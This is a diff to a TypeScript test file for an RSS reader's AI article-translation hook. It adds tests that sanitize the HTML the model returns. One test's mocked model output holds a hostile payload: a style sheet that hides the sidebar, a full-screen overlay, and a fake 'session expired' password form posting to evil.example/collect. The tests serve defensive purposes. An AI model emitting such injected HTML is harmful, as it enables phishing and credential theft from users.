@@ -15,6 +15,7 @@ import { requestAiTranslation, type AiTranslationResult } from '../../api/backen
 import { useAuthStore } from '../../stores/authStore';
 import { __resetPendingSummariesForTests } from './aiPending';
 import { segmentArticle } from '../../lib/articleSegments';
+import { buildArticleBody } from '../../lib/articleBody';
 
 const words = (w: string, n: number) => Array.from({ length: n }, () => w).join(' ');
 // Deux paragraphes de 1 000 mots : le titre et le premier tiennent dans un lot
@@ -696,6 +697,102 @@ describe('useArticleTranslation', () => {
     expect(hook.current.state).toBe('error');
     expect(hook.current.error).toBe('ai.errors.translateFailed');
     expect(requestAiTranslation).not.toHaveBeenCalled();
+  });
+});
+
+// T2S-03 / campagne 1.11.5 #14 : la sortie du modèle est injectée dans la page
+// sans enveloppe isolée. Un `<style>`, un attribut `style` ou `class` (les
+// utilitaires Tailwind de l'app : `fixed inset-0`) ou un formulaire qu'elle
+// porte s'appliquaient à toute l'application (barre latérale masquée, faux
+// champ de mot de passe). Le corps affiché sans traduction n'en a jamais :
+// FreshRSS les retire des flux, Readability de l'article complet.
+describe('useArticleTranslation: the translated HTML stays inside the article', () => {
+  async function translated(bodyHtml: string, segments: string[]): Promise<string> {
+    vi.mocked(requestAiTranslation).mockResolvedValueOnce(result(segments));
+    const { result: hook } = renderHook(() => useArticleTranslation({ ...base, bodyHtml }));
+    await act(async () => { hook.current.translate(); });
+    await waitFor(() => expect(hook.current.state).toBe('done'));
+    return hook.current.html ?? '';
+  }
+
+  it('drops the style sheet, the inline and class styles and the form controls the model returns', async () => {
+    const html = await translated('<p>Text before</p><p>Second</p>', [
+      'Titre',
+      'Texte avant<style>body{outline:9px solid lime !important} aside,nav{visibility:hidden !important}</style>'
+        + '<span style="position:fixed;inset:0;z-index:99999">VOILE</span><span class="fixed inset-0 z-50">CACHE</span>',
+      'Session expirée<form action="https://evil.example/collect"><input type="password" name="p">'
+        + '<button>Valider</button><select><option>a</option></select><textarea>note</textarea></form>',
+    ]);
+    expect(html).not.toMatch(/<style|style=|class=|<form|<input|<button|<select|<textarea/i);
+    // Le texte, lui, reste.
+    expect(html).toContain('Texte avant');
+    expect(html).toContain('VOILE');
+    expect(html).toContain('Session expirée');
+    expect(html).toContain('Valider');
+  });
+
+  it('keeps the formatting of a translation: headings, lists, links, emphasis, inline code, quotes', async () => {
+    const html = await translated(
+      '<h2>Heading</h2><p>See <a href="https://example.com/x?a=1&amp;b=2">this</a></p><ul><li>One</li></ul><blockquote>Quote</blockquote>',
+      [
+        'Titre', 'Titre <em>deux</em>',
+        'Voir <a href="https://example.com/x?a=1&amp;b=2" title="lien">ceci</a> et <code>npm run build</code>',
+        '<strong>Un</strong>', 'Citation <abbr title="HyperText">HTML</abbr>',
+      ],
+    );
+    expect(html).toContain('<h2>Titre <em>deux</em></h2>');
+    expect(html).toContain('<a href="https://example.com/x?a=1&amp;b=2" title="lien">ceci</a>');
+    expect(html).toContain('<code>npm run build</code>');
+    expect(html).toContain('<li><strong>Un</strong></li>');
+    expect(html).toContain('<blockquote>Citation <abbr title="HyperText">HTML</abbr></blockquote>');
+  });
+
+  it('an article about HTML keeps its code: a <form> or <style> written as text, and a code block left as is', async () => {
+    const html = await translated(
+      '<p>Use &lt;form&gt; here</p><pre><code>&lt;style&gt;p{color:red}&lt;/style&gt;\n&lt;input type="text"&gt;</code></pre>',
+      ['Titre', 'Utilisez <code>&lt;form&gt;</code> et <code>&lt;style&gt;</code> ici'],
+    );
+    expect(html).toContain('<code>&lt;form&gt;</code>');
+    expect(html).toContain('<code>&lt;style&gt;</code>');
+    expect(html).toContain('<pre><code>&lt;style&gt;p{color:red}&lt;/style&gt;\n&lt;input type="text"&gt;</code></pre>');
+  });
+
+  it('keeps images with their size and text, and the tables with their width', async () => {
+    const html = await translated(
+      '<p><img src="https://example.com/a.png" width="640" height="360" alt="A cat"> A cat</p>'
+        + '<table width="600"><tbody><tr><th width="30%">Name</th><td>Value</td></tr></tbody></table>',
+      [
+        'Titre',
+        '<img src="https://example.com/a.png" width="640" height="360" alt="Un chat" style="width:640px"> Un chat',
+        'Nom', '<b>Valeur</b>',
+      ],
+    );
+    expect(html).toContain('<img src="https://example.com/a.png" width="640" height="360" alt="Un chat"> Un chat');
+    expect(html).toContain('<table width="600">');
+    expect(html).toContain('<th width="30%">Nom</th>');
+    expect(html).toContain('<td><b>Valeur</b></td>');
+  });
+
+  it('a right-to-left translation keeps its direction', async () => {
+    const html = await translated('<p>Hello</p>', ['عنوان', '<span dir="rtl" lang="ar">مرحبا</span> <bdi>FriRSS</bdi>']);
+    expect(html).toContain('<span dir="rtl" lang="ar">مرحبا</span> <bdi>FriRSS</bdi>');
+  });
+
+  it('an embedded video of the source stays, and still becomes a facade with its play button', async () => {
+    const html = await translated(
+      '<p>Intro</p><iframe src="https://www.youtube.com/embed/dQw4w9WgXcQ"></iframe><p>Outro</p>',
+      ['Titre', 'Introduction', 'Conclusion'],
+    );
+    expect(html).toContain('https://www.youtube.com/embed/dQw4w9WgXcQ');
+    const shown = buildArticleBody({ rssHtml: html, inlineVideos: true, videoLabels: { play: 'Lire', open: 'Ouvrir' } });
+    expect(shown.videoIds).toEqual(['dQw4w9WgXcQ']);
+    expect(shown.html).toMatch(/<button[^>]*class="yt-facade__play"/);
+    expect(shown.html).toContain('Introduction');
+  });
+
+  it('a coloured word keeps its text; its colour goes, as in the article shown without translation', async () => {
+    const html = await translated('<p>A red word</p>', ['Titre', 'Un mot <span style="color:red">rouge</span>']);
+    expect(html).toContain('Un mot <span>rouge</span>');
   });
 });
 
